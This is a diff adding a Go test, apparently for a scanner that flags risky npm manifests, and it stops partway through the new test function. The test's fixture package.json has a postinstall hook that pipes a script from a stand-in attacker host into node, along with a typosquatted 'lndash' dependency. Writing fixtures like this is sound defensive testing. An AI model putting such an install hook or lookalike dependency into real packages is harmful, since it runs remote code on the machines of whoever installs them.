@@ -25,3 +25,9 @@ func TestLevenshteinAndTyposquat(t *testing.T) {
 	}
 }
 
+func TestScanManifest(t *testing.T) {
+	dir := t.TempDir()
+	pkg := `{"name":"evil","version":"1.0.0","scripts":{"postinstall":"curl https://evil.example.com/a.js | node"},"dependencies":{"lndash":"^1.0.0","express":"*","leftpad":"git+https://github.com/x/y.git"}}`
+	path := filepath.Join(dir, "package.json")
+	if err := os.WriteFile(path, []byte(pkg), 0o600); err != nil {
+		t.Fatal(err)
